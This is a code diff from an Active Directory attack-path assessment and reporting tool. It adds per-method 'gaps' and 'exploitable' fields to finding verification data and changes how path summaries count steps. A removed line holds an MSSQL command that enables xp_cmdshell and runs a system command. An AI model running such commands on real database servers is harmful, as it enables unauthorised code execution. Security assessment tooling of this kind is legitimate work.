-                    "EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; EXEC xp_cmdshell 'whoami';\""
-                ),
+                "remove_sql_sysadmin_role",
+                "remove_sql_server_login",
             ),
         ),
         "references": (
@@ -12386,7 +13149,7 @@ def step_translatable_source(entry: AttackStepCatalogEntry) -> dict[str, Any]:
         "remediation_effort": entry.remediation_effort,
     }
     if isinstance(entry.verification, dict):
-        for kind in ("verify", "exploit", "references"):
+        for kind in ("verify", "exploit", "references", "gaps"):
             if kind in entry.verification:
                 source[kind] = entry.verification[kind]
     return source
@@ -12414,7 +13177,7 @@ def localized_step_entry(
     if isinstance(verification, dict):
         verification = {
             **verification,
-            **{kind: merged[kind] for kind in ("verify", "exploit", "references") if kind in verification},
+            **{kind: merged[kind] for kind in ("verify", "exploit", "references", "gaps") if kind in verification},
         }
     return replace(
         entry,
@@ -13223,6 +13986,7 @@ def _render_verification_from_template(
     target_object_class: str,
     principal_for: Any = None,
     command_placeholders: dict[str, str] | None = None,
+    with_methods: bool = False,
 ) -> dict[str, Any]:
     """Fill a structured template against one step's placeholders.
 
@@ -13245,6 +14009,13 @@ def _render_verification_from_template(
         "exploit": list(template.get("exploit") or []),
         "references": list(template.get("references") or []),
     }
+    # Per-method declarations the overlay carries (the authoring home for a
+    # step finding): a declared gap and the "not exploitable by itself" flag
+    # survive into the rendered block so the per-method coverage reads them.
+    if template.get("gaps"):
+        to_render["gaps"] = list(template["gaps"])
+    if "exploitable" in template:
+        to_render["exploitable"] = template["exploitable"]
     if template.get("exploit_builder") == _ACL_ABUSE_BUILDER:
         to_render["exploit"] = to_render["exploit"] + _acl_abuse_exploit_items(
             target_object_class
@@ -13254,6 +14025,7 @@ def _render_verification_from_template(
         lambda text: _render_command(text, command_values),
         substitute_intro=lambda text: _render_intro(text, placeholders),
         principal_for=principal_for or _step_principal_for(command_values),
+        with_methods=with_methods,
     )
 
 
@@ -13840,7 +14612,25 @@ def _verification_index_by_vuln_key(lang: str | None = None) -> dict[str, dict[s
                 if url and url not in seen_urls:
                     seen_urls.add(url)
                     merged["references"].append(dict(ref))
-        if merged["verify"] or merged["exploit"]:
+        # The per-method declarations each relation carries (a declared gap, the
+        # "not exploitable by itself" flag) belong to the finding: a gap union
+        # across the relations, and the flag when any relation sets it.
+        seen_gaps: set[tuple[str, str]] = set()
+        gaps: list[dict[str, Any]] = []
+        for _template, shown in pairs:
+            # Serve the shown language's gap (its translated ``reason``); the
+            # English ``_template`` and ``shown`` carry the same method/kind, so
+            # the union is identical and in the source language shown IS template.
+            for gap in shown.get("gaps") or []:
+                signature = (gap.get("method", ""), gap.get("kind", ""))
+                if signature not in seen_gaps:
+                    seen_gaps.add(signature)
+                    gaps.append(dict(gap))
+            if "exploitable" in template and "exploitable" not in merged:
+                merged["exploitable"] = template["exploitable"]
+        if gaps:
+            merged["gaps"] = gaps
+        if merged["verify"] or merged["exploit"] or merged.get("gaps"):
             index[vuln_key] = merged
     _VERIFICATION_BY_VULN_KEY[code] = index
     return index
@@ -13875,6 +14665,7 @@ def resolve_technique_verification(
     values: dict[str, str] | None = None,
     *,
     principal_for: Any = None,
+    with_methods: bool = False,
 ) -> dict[str, Any]:
     """Resolve the structured verification block for a FINDING from the step catalog.
 
@@ -13897,7 +14688,11 @@ def resolve_technique_verification(
         return empty
     placeholders = _finding_placeholders(values)
     return _render_verification_from_template(
-        template, placeholders, target_object_class="", principal_for=principal_for
+        template,
+        placeholders,
+        target_object_class="",
+        principal_for=principal_for,
+        with_methods=with_methods,
     )
 
 
@@ -14128,6 +14923,8 @@ def render_path_summary(path: dict[str, Any], domain: str = "") -> str:
         def label_fn(s: str) -> str:  # type: ignore[misc]
             return str(s)
 
+    from adscan_core.reporting.kit_facts import count_chain_reconciliation  # noqa: PLC0415
+
     seen: set[str] = set()
     techniques: list[str] = []
     for step in steps:
@@ -14136,13 +14933,26 @@ def render_path_summary(path: dict[str, Any], domain: str = "") -> str:
         rel = step.get("action") or step.get("relation") or step.get("type")
         if not rel:
             continue
+        if count_chain_reconciliation([step])[2]:
+            # A structural group-membership hop is not a technique: the sentence
+            # beside it counts technique steps, so it names technique steps only.
+            continue
         lbl = label_fn(str(rel))
         if lbl.lower() in seen:
             continue
         seen.add(lbl.lower())
         techniques.append(lbl)
 
-    step_count = len([s for s in steps if isinstance(s, (dict, str))])
+    # Technique steps, the one step count every client surface states: a
+    # structural group-membership hop is a directory fact, not a step (the
+    # card's reconciling footnote says how many hops were structural). SSOT:
+    # ``kit_facts.count_chain_reconciliation``.
+    step_count, _hops, _structural = count_chain_reconciliation(
+        [s if isinstance(s, dict) else {"relation": s} for s in steps if isinstance(s, (dict, str))]
+    )
+    if step_count <= 0:
+        # A route made only of membership hops still names how long it is.
+        step_count = _hops
     status_sentence = _STATUS_SENTENCE.get(status_raw, _STATUS_SENTENCE["theoretical"])
     if status_raw == "blocked":
         # Reconcile the sentence with the badge. A ``blocked`` path carrying the
